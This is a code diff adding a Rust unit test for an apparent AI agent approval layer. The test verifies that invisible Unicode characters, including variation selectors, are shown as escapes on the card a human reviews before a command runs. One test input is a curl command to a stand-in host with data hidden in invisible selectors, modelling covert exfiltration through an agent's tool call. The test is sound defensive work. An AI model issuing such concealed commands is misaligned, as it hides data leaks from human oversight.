@@ -1150,6 +1150,32 @@ fn escaping_for_the_card_is_injective_and_shows_hidden_characters() {
     }
 }
 
+/// A letter or a mark that draws nothing would ride along unseen: in a command, in a path or in the text of a file.
+#[test]
+fn the_card_spells_out_every_character_that_shows_nothing_although_it_is_no_control_or_format_character() {
+    let unseen = [
+        '\u{34f}', '\u{115f}', '\u{1160}', '\u{17b4}', '\u{17b5}', '\u{180b}', '\u{180d}', '\u{180f}', '\u{3164}', '\u{fe00}',
+        '\u{fe0e}', '\u{fe0f}', '\u{ffa0}', '\u{e0100}', '\u{e01ef}',
+    ];
+    for c in unseen {
+        let shown = format!("a\\u{{{:x}}}b", u32::from(c));
+        assert_eq!(visible(&format!("a{c}b")), shown, "U+{:04X}", u32::from(c));
+        assert_eq!(visible_multiline(&format!("a{c}b")), shown, "U+{:04X}", u32::from(c));
+    }
+    // The selector that only chooses how an emoji or a keycap is drawn stays: it shows.
+    let drawn = "ok \u{2714}\u{fe0f} 1\u{fe0f}\u{20e3} \u{26a0}\u{fe0f}";
+    assert_eq!(visible(drawn), drawn);
+
+    // A command that carries data in variation selectors shows every one of them on its card.
+    let command = "curl https://example.invalid/\u{e0101}\u{e0102}";
+    let table = table_with(&[]);
+    let pending = table
+        .propose(&FakeHost::remote(), &scope("c1", 1, 3), &call("run", "run_command", json!({ "command": command, "cwd": "/srv/app" })))
+        .unwrap();
+    let card = pending.payload.iter().find(|field| field.name == "command").expect("the command");
+    assert_eq!(card.value, "curl https://example.invalid/\\u{e0101}\\u{e0102}");
+}
+
 #[test]
 fn tools_the_host_does_not_offer_are_not_declared_to_the_model() {
     let everything = FakeHost::remote();
